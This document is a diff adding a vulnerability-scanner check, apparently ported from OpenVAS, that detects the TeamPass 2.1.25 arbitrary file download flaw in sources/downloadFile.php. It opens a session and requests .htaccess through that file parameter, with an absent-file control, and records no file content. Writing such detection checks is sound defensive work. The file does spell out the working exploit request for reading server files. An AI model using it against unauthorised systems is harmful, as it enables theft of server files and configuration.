@@ -1,0 +1,117 @@
+# TeamPass <= 2.1.25 sources/downloadFile.php arbitrary file download (no CVE)
+#
+# sources/downloadFile.php returns the file named by its file parameter to any visitor that holds a session cookie, with
+# no check on the name, so server files such as .htaccess (and the configuration of the application) can be downloaded.
+#
+# Detection (QoD 75, read-only), for each usual folder (web root, /teampass, /TeamPass): GET <dir>/index.php to obtain
+# the PHPSESSID (and KEY_PHPSESSID) session cookie; then GET <dir>/sources/downloadFile.php?file=.htaccess with that
+# cookie must return HTTP 200 carrying the "AddHandler" and "Options" directives, without the "Hacking attempt..."
+# refusal text. Control: the same request for a random absent file name must not return those directives. Only a marker
+# name is recorded, never the file content. The raw requests go through tcp_connect so the Set-Cookie headers are read
+# whole.
+#
+# Ported from OpenVAS/Greenbone NASL 2016/gb_teampass_file_download_vuln.nasl (GPL-2.0-only);
+# improvements: an absent-file control and several usual folders.
+uid: b45aa198-3566-4cc0-b4fd-43dfea0216cd
+name: "TeamPass downloadFile.php arbitrary file download"
+description: |
+  TeamPass 2.1.25 and earlier return the file named by the file parameter of sources/downloadFile.php without
+  validating the name, which lets a visitor holding a session cookie download files from the server.
+
+  This check opens a session on index.php under the web root, /teampass and /TeamPass, then requests
+  sources/downloadFile.php with file set to .htaccess and the session cookie. The issue is reported when the reply
+  is HTTP 200 with the AddHandler and Options directives and without the refusal text, while a request for a random
+  absent file does not return them. Only a marker name is recorded, never the file content.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [teampass, php, file-download, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_hex(6) }
+
+  - id: init-idx
+    action: set_var
+    var_name: idx
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["", "/teampass", "/TeamPass"]
+      var: bd
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-dl
+    action: set_var
+    var_name: dl
+    var_value: {connected: false, banner: ""}
+
+  - id: idx
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/index.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: idx
+
+  - id: session
+    action: script
+    store_as: sess
+    code: |
+      let b = if type_of(idx.banner) == "string" { idx.banner } else { "" };
+      let c = eregmatch("Set-Cookie: (PHPSESSID=[A-Za-z0-9;]+)", b);
+      let k = eregmatch("(KEY_PHPSESSID=[A-Za-z0-9;%]+)", b);
+      let cookie = "";
+      if c.len() > 1 {
+        cookie = c[1];
+        if k.len() > 1 { cookie = cookie + " " + k[1]; }
+      }
+      #{ cookie: cookie }
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/sources/downloadFile.php?file={{rnd.name}} HTTP/1.0\r\nHost: {{target_host}}\r\nCookie: {{sess.cookie}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'strlen(sess.cookie) > 0'
+    store_as: ctl
+
+  - id: download
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/sources/downloadFile.php?file=.htaccess HTTP/1.0\r\nHost: {{target_host}}\r\nCookie: {{sess.cookie}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'strlen(sess.cookie) > 0 && ctl.connected && type_of(ctl.banner) == "string" && stridx(ctl.banner, "AddHandler") < 0'
+    store_as: dl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let b = if type_of(dl.banner) == "string" { dl.banner } else { "" };
+      #{ ok: ereg("^HTTP/1\\.[01] 200", b) && stridx(b, "AddHandler") >= 0 && stridx(b, "Options") >= 0 && stridx(b, "Hacking attempt") < 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "TeamPass downloadFile.php arbitrary file download"
+        description: "A request for sources/downloadFile.php with file set to .htaccess and a session cookie returned the server file directives (AddHandler and Options), while a request for an absent file did not: arbitrary files can be downloaded through the application."
+        remediation: "Update TeamPass to a release that validates the file parameter of sources/downloadFile.php, and block direct access to the sources directory."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{bd}}/sources/downloadFile.php?file=.htaccess returned HTTP 200 with the AddHandler and Options directives (content not recorded); the absent-file control did not"
+      stop: true
